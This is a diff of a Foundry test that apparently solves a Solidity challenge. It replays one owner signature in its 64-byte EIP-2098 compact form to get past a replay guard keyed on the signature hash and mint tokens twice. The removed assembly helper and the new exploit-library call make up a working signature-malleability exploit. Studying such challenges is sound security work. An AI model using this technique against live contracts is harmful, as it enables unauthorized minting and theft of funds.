@@ -5,8 +5,10 @@ pragma solidity ^0.8.30;
 import { Test } from "forge-std/Test.sol";
 import { Forger } from "../src/Forger.sol";
 import { ForgerFactory } from "../src/ForgerFactory.sol";
+import { SignatureMalleability } from "../exploit/SignatureMalleability.sol";
 
 contract ForgerSolverTest is Test {
+    using SignatureMalleability for bytes;
 
     ForgerFactory public factory;
     Forger public forger;
@@ -27,28 +29,12 @@ contract ForgerSolverTest is Test {
     }
 
     /// Test Plan:
-    /// 1. Get the 64 bytes signature from the 65 bytes one
-    /// 2. Call createNewTokensFromOwnerSignature with 
-    ///     65 bytes signature and then with the 64 bytes one from Forger
-    /// 3. Assert
-
-    function _getCompactSignature() internal view returns (bytes memory compactSig) {
-
-        bytes32 r;
-        bytes32 s;
-        uint8   v;
-        bytes memory sig = signature;           // local memory copy to point assembly at
-        assembly {
-            r := mload(add(sig, 0x20))          // first 32 bytes
-            s := mload(add(sig, 0x40))          // next 32 bytes
-            v := byte(0, mload(add(sig, 0x60))) // top byte of the 65th-byte word
-        }
-        bytes32 vs = bytes32(uint256(s) | (uint256(v - 27) << 255));
-        compactSig = abi.encodePacked(r, vs);   // 32 + 32 = 64 bytes
-    }
-
+    /// 1. Mint with the original 65-byte signature.
+    /// 2. Mint again with its 64-byte EIP-2098 compact form (SignatureMalleability.toCompact):
+    ///    same signer, different bytes -> dodges the signatureUsed[keccak256(sig)] guard.
+    /// 3. Assert totalSupply exceeds 100 ether.
     function testForgerSolver() public {
-        
+
         forger.createNewTokensFromOwnerSignature(
             signature,
             receiver,
@@ -58,7 +44,7 @@ contract ForgerSolverTest is Test {
         );
 
         forger.createNewTokensFromOwnerSignature(
-            _getCompactSignature(),
+            signature.toCompact(),
             receiver,
             amount,
             salt,
